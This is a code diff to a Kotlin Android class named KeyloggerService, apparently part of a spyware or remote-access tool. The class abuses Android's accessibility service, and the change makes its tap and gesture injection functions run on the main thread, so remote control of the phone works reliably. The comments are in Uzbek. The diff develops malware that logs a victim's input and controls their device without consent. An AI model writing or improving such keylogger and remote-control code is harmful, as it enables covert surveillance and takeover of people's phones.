@@ -9,6 +9,8 @@ import android.graphics.Bitmap
 import android.graphics.Path
 import android.hardware.HardwareBuffer
 import android.os.Build
+import android.os.Handler
+import android.os.Looper
 import android.util.Base64
 import android.view.Display
 import android.view.accessibility.AccessibilityEvent
@@ -21,6 +23,8 @@ import java.util.Locale
 import java.util.concurrent.CopyOnWriteArrayList
 
 class KeyloggerService : AccessibilityService() {
+
+    private val mainHandler = Handler(Looper.getMainLooper())
 
     companion object {
         @Volatile var instance: KeyloggerService? = null
@@ -139,7 +143,7 @@ class KeyloggerService : AccessibilityService() {
         }
     }
 
-    // --- YANGI: gesture boshqaruv funksiyalari ---
+    // --- YANGI: gesture boshqaruv funksiyalari (main oqimda) ---
 
     fun performTap(x: Float, y: Float, duration: Long = 80): Boolean {
         if (Build.VERSION.SDK_INT < Build.VERSION_CODES.N) return false
@@ -148,7 +152,8 @@ class KeyloggerService : AccessibilityService() {
             val g = GestureDescription.Builder()
                 .addStroke(GestureDescription.StrokeDescription(path, 0, duration))
                 .build()
-            dispatchGesture(g, null, null)
+            mainHandler.post { dispatchGesture(g, null, null) }
+            true
         } catch (_: Exception) { false }
     }
 
@@ -162,7 +167,8 @@ class KeyloggerService : AccessibilityService() {
             val g = GestureDescription.Builder()
                 .addStroke(GestureDescription.StrokeDescription(path, 0, duration))
                 .build()
-            dispatchGesture(g, null, null)
+            mainHandler.post { dispatchGesture(g, null, null) }
+            true
         } catch (_: Exception) { false }
     }
 
